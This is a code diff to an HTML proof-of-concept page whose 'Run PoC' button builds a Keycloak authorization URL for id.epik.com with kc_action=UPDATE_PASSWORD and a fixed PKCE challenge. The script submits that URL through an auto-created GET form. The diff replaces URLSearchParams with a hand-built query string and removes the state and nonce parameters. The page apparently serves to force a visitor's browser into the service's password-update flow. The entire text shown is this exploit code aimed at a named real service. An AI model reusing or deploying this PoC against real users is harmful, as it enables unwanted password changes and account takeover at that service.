@@ -9,21 +9,16 @@
     <button onclick="run()">Run PoC</button>
 <script>
     function run() {
-        const params = new URLSearchParams({
-            client_id: "account-console",
-            redirect_uri: "https://id.epik.com/auth/realms/epik/account/account-security/signing-in",
-            state: "6aab2612-14e6-42c1-bc5f-124befe8cb32",
-            response_mode: "query",
-            response_type: "code",
-            scope: "openid",
-            nonce: "82b40efe-cce0-469b-bf0a-ddeae88d26b1",
-            kc_action: "UPDATE_PASSWORD",
-            code_challenge: "9ji9fT-qS1DjIELPV1JbLcRsEo_02gC_sepajf8o6Og",
-            code_challenge_method: "S256"
-        });
         const url =
-            "https://id.epik.com/auth/realms/epik/protocol/openid-connect/auth?" +
-            params.toString();
+            "https://id.epik.com/auth/realms/epik/protocol/openid-connect/auth" +
+            "?client_id=account-console" +
+            "&redirect_uri=https%3A%2F%2Fid.epik.com%2Fauth%2Frealms%2Fepik%2Faccount%2Faccount-security%2Fsigning-in" +
+            "&response_mode=query" +
+            "&response_type=code" +
+            "&scope=openid" +
+            "&kc_action=UPDATE_PASSWORD" +
+            "&code_challenge=9ji9fT-qS1DjIELPV1JbLcRsEo_02gC_sepajf8o6Og" +
+            "&code_challenge_method=S256";
         const form = document.createElement("form");
         form.method = "GET";
         form.action = url;
